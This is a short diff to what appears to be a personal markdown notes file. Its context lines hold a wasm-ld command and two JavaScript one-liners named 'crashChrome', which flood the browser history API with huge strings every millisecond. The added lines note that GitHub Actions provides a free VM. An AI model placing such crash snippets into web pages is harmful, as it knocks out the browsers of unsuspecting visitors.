@@ -58,3 +58,6 @@ wasm-ld file.o -o file.wasm --no-entry --export-all --allow-undefined
   const crashChrome1 = () => setInterval(() => history.replaceState(Math.random().toString().repeat(6767), Math.random().toString().repeat(6767), Math.random().toString().repeat(6767)), 1)
   const crashChrome2 = () => setInterval(() => history.pushState(Math.random().toString().repeat(6767), Math.random().toString().repeat(6767), Math.random().toString().repeat(6767)), 1)
   ```
+
+# GitHub Actions
+* It gives you a VM for free (6 hour limit)
